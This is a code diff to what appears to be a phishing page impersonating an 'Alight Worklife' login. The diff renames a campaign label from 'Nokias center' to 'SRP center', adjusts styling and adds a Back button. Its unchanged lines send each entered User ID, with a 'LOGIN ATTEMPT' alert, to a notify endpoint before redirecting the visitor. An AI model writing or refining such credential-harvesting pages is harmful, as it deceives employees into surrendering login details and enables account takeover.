@@ -14,16 +14,13 @@ export default function LandingPage() {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - Nokias center </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT - SRP center </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
       if (!notifyRes.ok) {
         console.warn('Notify request failed');
       }
-
-
-    
 
     router.push('/login')
   }
@@ -32,12 +29,33 @@ export default function LandingPage() {
     <main className="bg-white px-[22px] py-5 font-sans pt-35 text-[#242424]">
 
       {/* Heading */}
-      <h1 className="mx-auto mb-[37px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
+      <h1 className="mx-auto mb-[37px] max-w-[522px] text-[27px] font-semibold leading-[1.2] tracking-[-0.5px]">
         Welcome to Alight Worklife
       </h1>
 
       {/* Login Card */}
       <section className="mx-auto box-border w-full max-w-[544px] rounded-[13px] border-2 border-[#d9d9d9] bg-white px-[33px] py-[36px]">
+
+        {/* Back Button */}
+        <button
+          type="button"
+          onClick={() => router.back()}
+          className="mb-[28px] flex cursor-pointer items-center gap-[10px] border-0 bg-transparent p-0 text-[16px] font-semibold text-[#2e6bb8]"
+        >
+          <svg
+            xmlns="http://www.w3.org/2000/svg"
+            viewBox="0 0 24 24"
+            fill="none"
+            stroke="currentColor"
+            strokeWidth="2.2"
+            strokeLinecap="round"
+            strokeLinejoin="round"
+            className="h-[18px] w-[18px]"
+          >
+            <polyline points="15 18 9 12 15 6" />
+          </svg>
+          Back
+        </button>
 
         <h2 className="mb-[25px] text-[15px] font-semibold leading-[1.3]">
           Enter your User ID.
